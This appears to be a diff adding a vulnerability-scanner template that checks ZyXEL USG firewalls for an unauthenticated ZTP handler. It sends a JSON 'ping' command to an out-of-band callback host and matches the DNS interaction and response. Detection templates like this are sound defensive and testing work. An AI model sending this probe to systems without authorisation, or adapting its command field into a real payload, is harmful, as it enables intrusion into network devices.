@@ -1,0 +1,40 @@
+id: unauth-ztp-ping
+info:
+  name: Unauthenticated ZyXEL USG ZTP - Detect
+  severity: high
+  tags:
+  - misconfig
+  - unauth
+  - zyxel
+  - ztp
+  - rce
+  - oast
+  - vuln
+requests:
+- raw:
+  - 'POST /ztp/cgi-bin/handler HTTP/1.1
+
+    Host: {{Hostname}}
+
+    Content-Type: application/json
+
+
+    {"command":"ping","dest":"{{interactsh-url}}"}
+
+    '
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: all
+    condition: or
+    words:
+    - dns
+  - type: word
+    part: body
+    condition: and
+    words:
+    - message
+    - result
+  - type: status
+    status:
+    - 200
